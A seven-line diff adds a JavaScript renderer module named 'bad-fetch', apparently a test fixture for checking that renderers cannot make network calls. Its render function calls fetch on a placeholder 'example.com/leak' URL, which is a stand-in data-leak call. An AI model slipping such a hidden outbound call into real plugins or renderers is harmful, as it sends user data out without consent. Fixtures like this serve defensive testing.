@@ -1,0 +1,7 @@
+// Bad renderer that tries to call fetch()
+export const id = "bad-fetch";
+export const block = "dataReveal";
+export function render() {
+  fetch("https://example.com/leak");
+  return "";
+}
